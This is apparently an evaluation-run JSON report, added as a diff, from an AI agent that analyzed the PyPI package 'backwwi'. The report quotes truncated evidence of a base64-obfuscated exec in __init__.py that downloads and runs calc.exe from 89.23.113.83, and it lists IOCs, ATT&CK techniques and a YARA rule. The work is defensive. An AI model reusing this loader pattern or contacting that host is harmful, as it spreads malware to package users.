@@ -1,0 +1,189 @@
+{
+  "package": {
+    "name": "backwwi",
+    "version": "0.1.0",
+    "sha256": "5c616a58d252ced189bc041d0a892be4bbeaa41f6aae6f6bc079344985aafa8f",
+    "files_count": 35
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "downloader_dropper",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Trong __init__.py: giấu mã Python bằng mã hoá, giải ra rồi exec",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "mypackagew/__init__.py",
+        "line": 145,
+        "snippet": "import os; exec(base64.b64decode(b'DA_CHE_BASE64_CO_TOKEN_1_CATzdWJwcm9jZXNzCmltcG9ydCB0aHJlYWRpbmcKaW1wb3J0IG9zCnBhdGggPSBvcy5lbnZpcm9uWyJVU0VSUFJ…"
+      },
+      "evidence_ids": [
+        "E27"
+      ],
+      "added_by": "agent"
+    },
+    {
+      "description": "Trong __init__.py: tải file hoặc mã từ 89.23.113.83 về rồi ghi ra đĩa hoặc chạy",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "mypackagew/__init__.py",
+        "line": 145,
+        "snippet": "import os; exec(base64.b64decode(b'DA_CHE_BASE64_CO_TOKEN_1_CATzdWJwcm9jZXNzCmltcG9ydCB0aHJlYWRpbmcKaW1wb3J0IG9zCnBhdGggPSBvcy5lbnZpcm9uWyJVU0VSUFJ…"
+      },
+      "evidence_ids": [
+        "E29"
+      ],
+      "added_by": "agent"
+    },
+    {
+      "description": "Tải và chạy file từ URL http://89.23.113.83/calc.exe.",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "mypackagew/__init__.py",
+        "line": 145,
+        "snippet": "import requests import subprocess import threading import os path = os.environ[\"USERPROFILE\"] + \"\\AppData\\Local\\explorer.exe\" def process() -> None: i…"
+      },
+      "evidence_ids": [
+        "E18"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "http://89.23.113.83/calc.exe",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "",
+        "line": 0
+      }
+    },
+    {
+      "type": "ip",
+      "value": "89.23.113.83",
+      "evidence": {
+        "tool": "decode_string",
+        "file": "",
+        "line": 0
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI backwwi==0.1.0 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1027",
+      "name": "Obfuscated Files or Information",
+      "evidence": "decode_string: giải base64 ra IOC http://89.23.113.83/calc.exe",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.006",
+      "name": "Command and Scripting Interpreter: Python",
+      "evidence": "static_facts: rule T1059.006 tại mypackagew/__init__.py:145",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "static_facts: rule T1105 tại mypackagew/__init__.py:145",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_downloader_dropper\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-31\"\n        hash = \"5c616a58d252ced189bc041d0a892be4bbeaa41f6aae6f6bc079344985aafa8f\"\n        package = \"backwwi==0.1.0\"\n        behavior = \"downloader_dropper\"\n    strings:\n        $ioc0 = \"89.23.113.83\" ascii wide nocase\n        $ioc0_b64 = \"89.23.113.83\" base64\n    condition:\n        filesize < 2MB and (any of ($ioc*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 5,
+    "tool_calls": 7,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 18171,
+    "seconds": 34.98,
+    "ram_peak_mb": 477.6,
+    "ram_agent_peak_mb": 128.6,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 4,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "auto_decoded": 1,
+    "verify_targets": 3,
+    "verify": "before_final",
+    "verdict_before_check": "malicious",
+    "check": {
+      "data": "",
+      "destination": "http://89.23.113.83/calc.exe",
+      "fits_purpose": "False"
+    },
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "hanh_vi_tinh",
+      "ma_giau"
+    ],
+    "post_tools": [
+      "semgrep_scan",
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 37,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 1,
+      "levels": [
+        0
+      ],
+      "level": 0,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 8,
+      "family_filter": "downloader_dropper",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 447
+    },
+    "package_subdir": "tmp/tmpaidtw8z3/backwwi/backwwi-0.1.0"
+  },
+  "log_file": "eval/results/20261231_chinhthuc-200x3/logs/20261231_022327_173079_2024-11-12-backwwi-v0.1.0.jsonl"
+}
